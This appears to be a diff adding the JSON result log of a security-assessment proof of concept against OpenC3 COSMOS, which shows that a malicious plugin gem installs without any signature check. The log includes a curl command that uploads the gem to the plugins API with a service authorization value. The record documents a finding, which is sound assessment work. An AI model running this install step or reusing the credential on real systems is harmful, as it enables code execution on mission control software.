@@ -1,0 +1,34 @@
+{
+  "poc_id": "POC-08",
+  "finding_id": "C-07",
+  "name": "Malicious Plugin Install (no signature check)",
+  "mitre": [
+    "T1195.002",
+    "T1505",
+    "T1543"
+  ],
+  "sparta": [
+    "PER-0002.01",
+    "EX-0012.01"
+  ],
+  "started": "2026-04-27T10:32:15.080171",
+  "mode": "build",
+  "steps": [],
+  "success": true,
+  "gem_path": "poc_results/openc3-cosmos-evilplugin-6.6.6.gem",
+  "gem_sha256": "0d8a2dd29a953b4ad9962eaafff6afb2f09c4538e4326ea3fdba0710605a490e",
+  "log": [
+    "[2026-04-27 10:32:15.080] ================================================================",
+    "[2026-04-27 10:32:15.080] POC-08 (C-07) — OpenC3 plugin signature verification bypass",
+    "[2026-04-27 10:32:15.080] ================================================================",
+    "[2026-04-27 10:32:15.080] [*] Building malicious gem in-memory...",
+    "[2026-04-27 10:32:15.081] [+] Built gem: poc_results/openc3-cosmos-evilplugin-6.6.6.gem (10240 bytes)",
+    "[2026-04-27 10:32:15.081]     metadata.gz sha256 = 0237f55e7b48fcefc3701e561332f6950ce61f5eaa5e4b99de82611be437546f",
+    "[2026-04-27 10:32:15.081]     data.tar.gz sha256 = 25857789fad2d7206b35f74a9e3c0afd320a08c7c54251e6b876a4a168567dec",
+    "[2026-04-27 10:32:15.081] \n[RESULT] gem ready at poc_results/openc3-cosmos-evilplugin-6.6.6.gem — install manually via",
+    "[2026-04-27 10:32:15.081]   curl -H 'Authorization: openc3service' -F plugin=@poc_results/openc3-cosmos-evilplugin-6.6.6.gem http://127.0.0.1:2900/openc3-api/plugins?scope=DEFAULT",
+    "[2026-04-27 10:32:15.081] \n================================================================",
+    "[2026-04-27 10:32:15.081] [RESULT] success=True",
+    "[2026-04-27 10:32:15.081] ================================================================"
+  ]
+}
